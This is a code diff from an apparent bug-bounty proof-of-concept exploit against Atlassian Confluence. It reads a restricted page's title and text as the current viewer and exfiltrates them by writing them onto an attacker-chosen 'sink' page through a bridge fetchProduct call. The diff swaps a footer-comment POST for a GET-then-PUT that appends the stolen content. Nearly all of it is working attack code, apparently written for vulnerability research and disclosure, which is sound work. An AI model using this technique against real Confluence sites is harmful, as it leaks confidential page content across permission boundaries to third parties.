@@ -83,23 +83,35 @@
     line('page title', stolen.title || '(none)');
     if (stolen.text) line('page text', stolen.text.slice(0, 160));
     if (r.status !== 200 || !stolen.text) return;
-    var comment = '<p>[BCM-PoC exfil] stolen from restricted page as this viewer:</p>' +
+    var exfil = '<hr /><p>[BCM-PoC exfil] stolen from the restricted page as this viewer:</p>' +
       '<p>title: ' + esc(stolen.title) + '</p>' +
       '<p>text: ' + esc(stolen.text.slice(0, 300)) + '</p>';
     return bridge.callBridge('fetchProduct', {
       product: 'confluence',
-      restPath: '/wiki/api/v2/footer-comments',
-      fetchRequestInit: {
-        method: 'POST',
-        headers: [['Accept', 'application/json'], ['Content-Type', 'application/json'], ['X-Atlassian-Token', 'no-check']],
-        body: JSON.stringify({
-          pageId: String(SINK_ID),
-          body: { representation: 'storage', value: comment }
-        })
-      }
-    }).then(function (w) {
-      big('exfil comment POST: ' + w.status);
-      line('sink page', 'https://bugbounty-test-ladinxc.atlassian.net/wiki/pages/viewpage.action?pageId=' + SINK_ID);
+      restPath: '/wiki/api/v2/pages/' + SINK_ID + '?body-format=storage',
+      fetchRequestInit: { method: 'GET', headers: [['Accept', 'application/json']] }
+    }).then(function (g) {
+      var page = JSON.parse(g.body);
+      var cur = (page.body && page.body.storage && page.body.storage.value) || '';
+      return bridge.callBridge('fetchProduct', {
+        product: 'confluence',
+        restPath: '/wiki/api/v2/pages/' + SINK_ID,
+        fetchRequestInit: {
+          method: 'PUT',
+          headers: [['Accept', 'application/json'], ['Content-Type', 'application/json']],
+          body: JSON.stringify({
+            id: SINK_ID,
+            status: 'current',
+            title: page.title,
+            spaceId: page.spaceId,
+            body: { representation: 'storage', value: cur + exfil },
+            version: { number: page.version.number + 1 }
+          })
+        }
+      }).then(function (w) {
+        big('exfil page PUT: ' + w.status);
+        line('sink page', 'https://bugbounty-test-ladinxc.atlassian.net/wiki/pages/viewpage.action?pageId=' + SINK_ID);
+      });
     });
   }).catch(function (e) {
     line('error', String(e).slice(0, 200));
